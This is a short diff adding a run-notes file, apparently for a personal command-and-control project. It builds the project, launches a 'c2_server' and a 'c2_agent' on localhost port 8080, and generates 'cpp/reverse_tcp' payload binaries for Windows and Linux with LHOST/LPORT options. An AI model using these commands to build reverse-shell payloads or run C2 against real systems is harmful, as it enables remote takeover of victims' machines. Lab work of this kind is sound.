@@ -1,0 +1,13 @@
+cd /home/hello/Desktop/nyang
+make clean
+make
+
+cd /home/hello/Desktop/nyang
+./c2_server 8080
+
+cd /home/hello/Desktop/nyang
+./c2_agent 127.0.0.1 8080
+
+build -p cpp/reverse_tcp LHOST=127.0.0.1 LPORT=8080 -f exe > agent.exe
+
+build -p cpp/reverse_tcp LHOST=127.0.0.1 LPORT=8080 -f elf > agent
